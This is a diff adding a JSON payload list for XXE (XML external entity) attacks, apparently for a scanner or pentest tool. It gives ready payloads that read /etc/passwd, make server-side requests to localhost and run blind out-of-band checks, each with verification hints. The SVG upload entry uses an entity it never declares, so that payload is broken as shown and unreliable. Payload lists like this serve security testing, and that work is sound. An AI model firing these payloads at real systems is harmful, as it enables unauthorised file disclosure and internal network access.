@@ -1,0 +1,42 @@
+[
+  {
+    "bug_class": "xxe",
+    "context": "xml body file read",
+    "tech": "php",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+    "encoding": "none",
+    "expected_signal": "file content in XML response",
+    "verify": "search response for root: marker; one request at a time"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "xml body ssrf",
+    "tech": "java",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY x SYSTEM \"http://127.0.0.1:80/\">]><r>&x;</r>",
+    "encoding": "none",
+    "expected_signal": "internal fetch or error message",
+    "verify": "response diff or OOB callback"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "parameter entity blind",
+    "tech": "php",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % f SYSTEM \"http://127.0.0.1:80/\">%f;]><r/>",
+    "encoding": "none",
+    "expected_signal": "blind OOB hit",
+    "verify": "OOB token callback confirmation"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "svg upload parser",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<svg xmlns=\"http://www.w3.org/2000/svg\"><text>&xxe;</text></svg>",
+    "encoding": "none",
+    "expected_signal": "parser resolves entity",
+    "verify": "upload then fetch processed asset"
+  }
+]
